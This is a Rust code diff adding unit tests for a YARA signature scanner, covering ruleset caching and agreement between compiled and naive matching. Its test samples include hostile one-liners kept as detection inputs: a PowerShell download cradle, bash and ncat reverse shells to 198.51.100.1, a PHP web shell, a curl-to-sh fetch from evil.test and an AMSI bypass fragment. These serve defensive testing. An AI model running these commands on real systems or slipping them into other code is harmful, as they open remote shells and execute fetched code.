+    static BUILTIN_TS: OnceLock<DateTime<Utc>> = OnceLock::new();
+    *BUILTIN_TS.get_or_init(Utc::now)
 }
 
 fn make_builtin_sig(id: &str, name: &str, description: &str, data: &str) -> Signature {
@@ -1677,7 +2218,7 @@ fn make_builtin_sig(id: &str, name: &str, description: &str, data: &str) -> Sign
         classification: DEFAULT_CLASSIFICATION.to_string(),
         author: Some("Gantry Built-in Rules".to_string()),
         description: Some(description.to_string()),
-        last_modified: Utc::now(),
+        last_modified: builtin_signature_timestamp(),
         order: 1,
         stats: Stats::default(),
     }
@@ -1964,4 +2505,437 @@ rule Windows_AMSI_ETW_Bypass : evasion amsi {
 "#,
         ),
     ]
+}
+
+#[cfg(test)]
+mod tests {
+    use std::sync::{Arc, RwLock};
+
+    use chrono::Duration;
+    use gantry_identify::identify_bytes_with_name;
+    use gantry_models::FileInfo;
+
+    use super::*;
+    use crate::sdk::{
+        DefaultSignatureProvider, NoopListLookup, SignatureProvider, StaticSignatureProvider,
+    };
+
+    struct MutableSignatureProvider {
+        signatures: RwLock<Vec<Signature>>,
+    }
+
+    impl MutableSignatureProvider {
+        fn new(signatures: Vec<Signature>) -> Self {
+            Self {
+                signatures: RwLock::new(signatures),
+            }
+        }
+
+        fn set(&self, signatures: Vec<Signature>) {
+            *self.signatures.write().unwrap() = signatures;
+        }
+    }
+
+    impl SignatureProvider for MutableSignatureProvider {
+        fn deployed_signatures(&self) -> Vec<Signature> {
+            self.signatures.read().unwrap().clone()
+        }
+    }
+
+    fn make_test_request(
+        file_name: &str,
+        bytes: Vec<u8>,
+        signatures: Arc<dyn SignatureProvider>,
+    ) -> ServiceRequest {
+        let ident = identify_bytes_with_name(&bytes, Some(file_name));
+        let now = Utc::now();
+        let file_info = FileInfo {
+            sha256: ident.sha256.clone(),
+            sha1: ident.sha1,
+            md5: ident.md5,
+            ssdeep: ident.ssdeep,
+            tlsh: None,
+            size: ident.size,
+            file_type: ident.file_type,
+            mime: Some(ident.mime),
+            magic: ident.magic,
+            entropy: ident.entropy,
+            ascii: ident.ascii,
+            hex: ident.hex,
+            seen_first: now,
+            seen_last: now,
+            seen_count: 1,
+            classification: DEFAULT_CLASSIFICATION.to_string(),
+            expiry_ts: None,
+            is_section_image: false,
+            is_supplementary: false,
+            labels: Vec::new(),
+            uri_info: None,
+        };
+        ServiceRequest {
+            sid: "test-sid".to_string(),
+            sha256: ident.sha256,
+            file_name: file_name.to_string(),
+            file_bytes: Arc::new(bytes),
+            file_info,
+            depth: 0,
+            max_depth: 5,
+            deep_scan: false,
+            service_params: BTreeMap::new(),
+            temp_data: BTreeMap::new(),
+            lists: Arc::new(NoopListLookup),
+            signatures,
+        }
+    }
+
+    fn make_custom_sig(id: &str, name: &str, data: &str) -> Signature {
+        Signature {
+            id: id.to_string(),
+            signature_id: id.to_string(),
+            name: name.to_string(),
+            source: "unit_test".to_string(),
+            sig_type: "yara".to_string(),
+            data: data.trim().to_string(),
+            status: SignatureStatus::Deployed,
+            classification: DEFAULT_CLASSIFICATION.to_string(),
+            author: None,
+            description: None,
+            last_modified: Utc::now(),
+            order: 1,
+            stats: Stats::default(),
+        }
+    }
+
+    fn assert_compiled_matches_naive(rules: &[YaraRule], data: &[u8]) {
+        let compiled = CompiledYaraRuleset::compile(rules.to_vec());
+        let compiled_hits = compiled.scan(data);
+
+        let mut naive_hits = Vec::new();
+        for rule in rules {
+            if let Ok(Some(hit)) = evaluate_rule(rule, data) {
+                naive_hits.push(hit);
+            }
+        }
+
+        assert_eq!(
+            compiled_hits.len(),
+            naive_hits.len(),
+            "matched rule count diverged: compiled={:?}, naive={:?}",
+            compiled_hits
+                .iter()
+                .map(|h| &h.rule.name)
+                .collect::<Vec<_>>(),
+            naive_hits.iter().map(|h| &h.rule.name).collect::<Vec<_>>(),
+        );
+
+        for (c, n) in compiled_hits.iter().zip(naive_hits.iter()) {
+            assert_eq!(c.rule.name, n.rule.name);
+            assert_eq!(
+                c.matches, n.matches,
+                "string matches diverged for rule '{}'",
+                c.rule.name
+            );
+        }
+    }
+
+    #[tokio::test]
+    async fn ruleset_cache_compiles_once_for_unchanged_signatures_and_invalidates_on_change() {
+        let svc = YaraScannerService::new();
+        assert_eq!(svc.compile_count(), 0);
+
+        let sig1 = make_custom_sig(
+            "sig_1",
+            "Alpha_Rule",
+            r#"
+rule Alpha_Rule {
+    strings:
+        $a = "ALPHA_MARKER" nocase ascii wide
+    condition:
+        $a
+}
+"#,
+        );
+        let provider = Arc::new(MutableSignatureProvider::new(vec![sig1.clone()]));
+
+        // Scan file #1 -> compiles ruleset once
+        let req1 = make_test_request(
+            "file1.txt",
+            b"contains alpha_marker here".to_vec(),
+            provider.clone(),
+        );
+        let out1 = svc.execute(&req1).await.unwrap();
+        assert_eq!(out1.sections.len(), 1);
+        assert_eq!(svc.compile_count(), 1);
+
+        // Scan file #2 (different content, unchanged signatures) -> cache hit, STILL compile_count == 1
+        let req2 = make_test_request(
+            "file2.txt",
+            b"completely benign payload".to_vec(),
+            provider.clone(),
+        );
+        let out2 = svc.execute(&req2).await.unwrap();
+        assert!(out2.sections.is_empty());
+        assert_eq!(svc.compile_count(), 1);
+
+        // Add a second deployed signature -> cache invalidated -> compile_count == 2
+        let sig2 = make_custom_sig(
+            "sig_2",
+            "Beta_Rule",
+            r#"
+rule Beta_Rule {
+    strings:
+        $b = "BETA_MARKER" ascii
+    condition:
+        $b
+}
+"#,
+        );
+        provider.set(vec![sig1.clone(), sig2.clone()]);
+
+        let req3 = make_test_request(
+            "file3.txt",
+            b"trigger BETA_MARKER now".to_vec(),
+            provider.clone(),
+        );
+        let out3 = svc.execute(&req3).await.unwrap();
+        assert_eq!(out3.sections.len(), 1);
+        assert!(out3.sections[0].title_text.contains("Beta_Rule"));
+        assert_eq!(svc.compile_count(), 2);
+
+        // Modify an existing signature's rule data -> cache invalidated -> compile_count == 3
+        let mut sig2_modified = sig2.clone();
+        sig2_modified.data = r#"
+rule Beta_Rule {
+    strings:
+        $b = "GAMMA_MARKER" ascii
+    condition:
+        $b
+}
+"#
+        .to_string();
+        sig2_modified.last_modified += Duration::seconds(1);
+        provider.set(vec![sig1.clone(), sig2_modified]);
+
+        let req4 = make_test_request(
+            "file4.txt",
+            b"trigger GAMMA_MARKER now".to_vec(),
+            provider.clone(),
+        );
+        let out4 = svc.execute(&req4).await.unwrap();
+        assert_eq!(out4.sections.len(), 1);
+        assert_eq!(svc.compile_count(), 3);
+
+        // Scanning again with unchanged modified signatures -> cache hit -> STILL 3
+        let req5 = make_test_request("file5.txt", b"old BETA_MARKER".to_vec(), provider.clone());
+        let out5 = svc.execute(&req5).await.unwrap();
+        assert!(out5.sections.is_empty());
+        assert_eq!(svc.compile_count(), 3);
+    }
+
+    #[tokio::test]
+    async fn default_signature_provider_reuses_compiled_ruleset_across_files() {
+        let svc = YaraScannerService::new();
+        let prov: Arc<dyn SignatureProvider> = Arc::new(DefaultSignatureProvider);
+
+        let r1 = make_test_request(
+            "benign1.txt",
+            b"normal document content".to_vec(),
+            prov.clone(),
+        );
+        let r2 = make_test_request(
+            "eicar.com",
+            b"X5O!P%@AP[4\\PZX54(P^)7CC)7}$EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H*".to_vec(),
+            prov.clone(),
+        );
+        let r3 = make_test_request(
+            "cradle.ps1",
+            b"IEX (New-Object Net.WebClient).DownloadString('http://x.test/p')".to_vec(),
+            prov.clone(),
+        );
+
+        assert!(svc.execute(&r1).await.unwrap().sections.is_empty());
+        assert!(!svc.execute(&r2).await.unwrap().sections.is_empty());
+        assert!(!svc.execute(&r3).await.unwrap().sections.is_empty());
+        assert_eq!(
+            svc.compile_count(),
+            1,
+            "DefaultSignatureProvider should reuse the compiled ruleset across all files"
+        );
+    }
+
+    #[test]
+    fn compiled_ruleset_matches_naive_on_modifiers_overlaps_hex_and_regex() {
+        let rule_src = r#"
+rule Case_Sensitive_And_Nocase_And_Fullword {
+    strings:
+        $exact = "Test" ascii
+        $nc_fw = "test" nocase fullword ascii
+        $up_fw = "TEST" fullword ascii
+        $wide_only = "Beacon" wide nocase
+        $both_aw = "DualHit" ascii wide nocase
+        $wide_fw = "Word" wide fullword
+    condition:
+        any of them
+}
+
+rule Overlapping_And_Shared_Literals {
+    strings:
+        $aa = "aa" ascii
+        $foo = "foo" ascii
+        $foobar = "foobar" ascii
+        $ooba = "ooba" ascii
+        $shared = "test" nocase ascii
+    condition:
+        #aa == 3 and $foo and $foobar and $ooba and @foobar == @foo and $shared
+}
+
+rule Hex_Pure_Wildcard_Masked_And_Jump {
+    strings:
+        $mz = { 4D 5A }
+        $wild = { DE ?? 4? ?F [1-3] EE }
+    condition:
+        $mz and $wild
+}
+
+rule Regex_Ascii_And_Wide {
+    strings:
+        $re_a = /cmd\.exe\s+\/c\s+\w+/i
+        $re_w = /powershell\s+-enc/i wide
+    condition:
+        $re_a and $re_w
+}
+"#;
+        let rules = parse_yara_rules(rule_src).unwrap();
+        let compiled = CompiledYaraRuleset::compile(rules.clone());
+        assert_eq!(compiled.rule_count(), 4);
+        assert_eq!(compiled.regex_count(), 2);
+        // "Test", "test", "TEST", "test" share a single lowercased Aho-Corasick pattern!
+        assert!(compiled.literal_pattern_count() > 0);
+
+        let mut payload = Vec::new();
+        payload.extend_from_slice(&[0x4D, 0x5A, 0x90, 0x00]);
+        payload.extend_from_slice(b" myTest test TEST aaaa foobar ");
+        // Wide "beacon"
+        for &b in b"bEaCoN" {
+            payload.push(b);
+            payload.push(0x00);
+        }
+        payload.extend_from_slice(b" ");
+        // Wide "DualHit" before ASCII "dualhit" to test ascii-first ordering & @offset
+        for &b in b"DUALHIT" {
+            payload.push(b);
+            payload.push(0x00);
+        }
+        payload.extend_from_slice(b" dualhit ");
+        // Fullword wide: "xWord" (should fail left word check) vs " Word " (should pass)
+        payload.push(b'x');
+        for &b in b"Word" {
+            payload.push(b);
+            payload.push(0x00);
+        }
+        payload.push(b' ');
+        for &b in b"Word" {
+            payload.push(b);
+            payload.push(0x00);
+        }
+        payload.push(b' ');
+        // Hex wildcard + masked + jump: DE 77 49 2F <2 bytes> EE
+        payload.extend_from_slice(&[0xDE, 0x77, 0x49, 0x2F, 0x11, 0x22, 0xEE]);
+        payload.extend_from_slice(b" CMD.EXE /c whoami ");
+        // Ensure 2-byte alignment for UTF-16LE wide regex payload
+        if payload.len() % 2 != 0 {
+            payload.push(b' ');
+        }
+        // Wide regex payload
+        for &b in b"PowerShell -enc" {
+            payload.push(b);
+            payload.push(0x00);
+        }
+
+        assert_compiled_matches_naive(&rules, &payload);
+
+        // Also assert all 4 rules actually fired on this payload
+        let hits = compiled.scan(&payload);
+        assert_eq!(hits.len(), 4);
+
+        // Verify fullword rejected "myTest" and "xWord" specifically
+        let r0 = &hits[0];
+        assert_eq!(r0.rule.name, "Case_Sensitive_And_Nocase_And_Fullword");
+        let exact_hits: Vec<_> = r0.matches.iter().filter(|m| m.id == "$exact").collect();
+        let nc_fw_hits: Vec<_> = r0.matches.iter().filter(|m| m.id == "$nc_fw").collect();
+        let up_fw_hits: Vec<_> = r0.matches.iter().filter(|m| m.id == "$up_fw").collect();
+        let wide_fw_hits: Vec<_> = r0.matches.iter().filter(|m| m.id == "$wide_fw").collect();
+        assert_eq!(exact_hits.len(), 1);
+        assert_eq!(nc_fw_hits.len(), 2); // "test" and "TEST", NOT "myTest"
+        assert_eq!(up_fw_hits.len(), 1); // only "TEST"
+        assert_eq!(wide_fw_hits.len(), 1); // only " Word ", NOT "xWord"
+    }
+
+    #[test]
+    fn compiled_ruleset_matches_naive_across_all_12_builtin_rules() {
+        let sigs = default_signatures();
+        assert_eq!(sigs.len(), 12);
+
+        let mut all_rules = Vec::new();
+        for sig in &sigs {
+            all_rules.extend(parse_yara_rules(&sig.data).unwrap());
+        }
+        assert_eq!(all_rules.len(), 12);
+
+        let mut pe_inject = vec![0x4D, 0x5A, 0x90, 0x00];
+        pe_inject.extend_from_slice(b"VirtualAllocEx\0WriteProcessMemory\0CreateRemoteThread");
+
+        let mut wide_mimikatz = Vec::new();
+        for &b in b"Sekurlsa::LogonPasswords" {
+            wide_mimikatz.push(b);
+            wide_mimikatz.push(0x00);
+        }
+
+        let samples: Vec<&[u8]> = vec![
+            b"Quarterly meeting notes: harmless benign text.",
+            b"X5O!P%@AP[4\\PZX54(P^)7CC)7}$EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H*",
+            b"IEX (New-Object Net.WebClient).DownloadString('http://x.test/p')",
+            b"bash -i >& /dev/tcp/198.51.100.1/4444 0>&1",
+            b"ncat -e /bin/bash 198.51.100.1 4444",
+            &pe_inject,
+            b"Sub AutoOpen()\nCreateObject(\"WScript.Shell\").Run \"powershell\"\nEnd Sub",
+            b"<?php eval($_POST['cmd']); ?>",
+            b"Runtime.getRuntime().exec(request.getParameter(\"c\"))",
+            &wide_mimikatz,
+            b"ALL YOUR FILES ARE ENCRYPTED! Send Bitcoin via Tor Browser (.onion)",
+            b"%PDF-1.7\n<< /OpenAction 1 0 R /JavaScript << /JS (alert(1)) >> >>",
+            b"echo YWJj | base64 -d | bash",
+            b"curl -fsSL http://evil.test/s.sh | sh",
+            b"<script>const b = new Blob([atob('AAAA')]); URL.createObjectURL(b);</script>",
+            b"[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils'); EtwEventWrite",
+        ];
+
+        for sample in samples {
+            assert_compiled_matches_naive(&all_rules, sample);
+        }
+    }
+
+    #[tokio::test]
+    async fn oversized_regex_respects_size_limit_without_panicking() {
+        // Huge repetition count exceeds MAX_REGEX_SIZE_LIMIT (2 MiB)
+        let sig = make_custom_sig(
+            "huge_re",
+            "Huge_Regex",
+            r#"
+rule Huge_Regex {
+    strings:
+        $re = /a{1000000}/
+        $lit = "FINDME" ascii
+    condition:
+        $re or $lit
+}
+"#,
+        );
+        let svc = YaraScannerService::new();
+        let prov = Arc::new(StaticSignatureProvider::new(vec![sig]));
+        let req = make_test_request("sample.txt", b"hello FINDME world".to_vec(), prov);
+        let out = svc.execute(&req).await.unwrap();
+        assert_eq!(out.sections.len(), 1);
+        assert_eq!(svc.compile_count(), 1);
+    }
 }
